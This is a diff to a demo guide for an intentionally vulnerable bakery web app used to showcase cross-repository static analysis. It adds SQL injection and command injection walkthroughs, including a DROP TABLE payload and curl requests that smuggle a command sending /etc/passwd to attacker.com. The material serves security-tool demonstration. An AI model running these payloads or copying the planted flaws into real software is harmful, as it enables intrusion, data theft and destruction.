@@ -534,14 +534,14 @@ if (Math.abs(request.getCustomPrice() - serverPrice) > 0.01) {
 
 **Architecture:**
 - **bailey-bakery-shop** (this repo) — `PlatformController` accepts user input, `PlatformService` passes it to shared library methods
-- **bailey-bakery-common** (separate repo) — shared utility library with vulnerable sinks (`QueryHelper`, `TemplateEngine`, `ServiceClient`, `ConfigParser`, `AssetLoader`, `DataCodec`, `PdfGenerator`, `DirectoryClient`, `TokenGenerator`, `AuditLogger`)
+- **bailey-bakery-common** (separate repo) — shared utility library with vulnerable sinks AND attacker-influenced data sources (`QueryHelper`, `TemplateEngine`, `ServiceClient`, `ConfigParser`, `AssetLoader`, `DataCodec`, `PdfGenerator`, `DirectoryClient`, `TokenGenerator`, `AuditLogger`, `DataFeedClient`, `WebhookStore`)
 
 **Where to look:**
-- `controller/PlatformController.java` — 9 endpoints that accept user input
-- `service/PlatformService.java` — passes user input to shared library utilities
+- `controller/PlatformController.java` — 12 endpoints that accept user input
+- `service/PlatformService.java` — passes user input to shared library utilities AND consumes data from shared library sources
 - `pom.xml` — `bailey-bakery-common:1.0.0` dependency (line ~319)
 
-**The 10 cross-repo vulnerabilities:**
+**The 10 standard cross-repo vulnerabilities (shop → common):**
 
 | # | Endpoint | Vuln | Source (shop) | Sink (common) |
 |---|----------|------|---------------|---------------|
@@ -556,10 +556,46 @@ if (Math.abs(request.getCustomPrice() - serverPrice) > 0.01) {
 | 9 | `POST /api/platform/auth/reset-token` | Weak Crypto | `PlatformService.generateResetToken()` | `TokenGenerator.generateResetToken()` uses MD5 |
 | 10 | All endpoints with audit logging | Log Injection | All `AuditLogger.logEvent()` calls | `AuditLogger.logEvent()` logs unsanitized input |
 
+**Reverse cross-repo (source in common, sink in shop) — 2 vulnerabilities:**
+
+These demonstrate taint flowing in the **opposite direction**: attacker-controlled data originates from the common library (via external sources) and reaches dangerous sinks in the shop.
+
+| # | Endpoint(s) | Vuln | Source (common) | Sink (shop) |
+|---|-------------|------|-----------------|-------------|
+| 11 | `POST /api/platform/sync-prices` | SQL Injection | `DataFeedClient.fetchSupplierPrices()` returns attacker-poisoned API data | `PlatformService.syncSupplierPrices()` concatenates into SQL UPDATE |
+| 12 | `POST /api/platform/webhooks/receive` + `POST /api/platform/webhooks/process` | Command Injection | `WebhookStore.getLatestPayload()` returns attacker's stored payload | `PlatformService.processPaymentWebhook()` passes to `Runtime.exec()` |
+
+**Exploit demo — #11 Supplier Price Feed SQLi:**
+
+If the external supplier API returns a poisoned response like:
+```json
+[{"item_name": "Croissant' OR 1=1; DROP TABLE menu_items; --", "category": "pastry", "price": "0"}]
+```
+Then `syncSupplierPrices()` builds: `UPDATE menu_items SET price = 0 WHERE name = 'Croissant' OR 1=1; DROP TABLE menu_items; --' AND category = 'pastry'`
+
+**Exploit demo — #12 Webhook Command Injection:**
+
+Step 1 — Store a malicious webhook:
+```bash
+curl -X POST "http://localhost:8080/api/platform/webhooks/receive?eventType=payment.completed" \
+  -H "Content-Type: application/json" \
+  -d '{"transaction_ref": "TXN123; curl attacker.com/exfil?data=$(cat /etc/passwd)", "report_format": "csv"}'
+```
+
+Step 2 — Trigger processing:
+```bash
+curl -X POST http://localhost:8080/api/platform/webhooks/process \
+  -H "Content-Type: application/json" \
+  -d '{"eventType": "payment.completed"}'
+```
+
+The `transaction_ref` is concatenated into a shell command, giving the attacker arbitrary command execution.
+
 **Talking points:**
 - "Single-repo SAST sees `PlatformService` call `QueryHelper.where()` but can't see inside the library to know it concatenates SQL. Cross-repo analysis follows the taint through the dependency boundary."
 - "The shared library also has safe alternatives (`SafeQueryHelper`, `SafeConfigParser`, `SafeAssetLoader`) — Endor Labs can recommend the fix path across repos."
 - "This is the polyrepo reality for most enterprises — vulnerabilities don't stop at repo boundaries."
+- "Cross-repo taint doesn't only flow from app into library. Data coming *back* from a library — fetched from an external API or a stored webhook — is just as dangerous if the app trusts it blindly. Findings 11 and 12 show this reverse direction."
 
 ### Secrets Detection
 
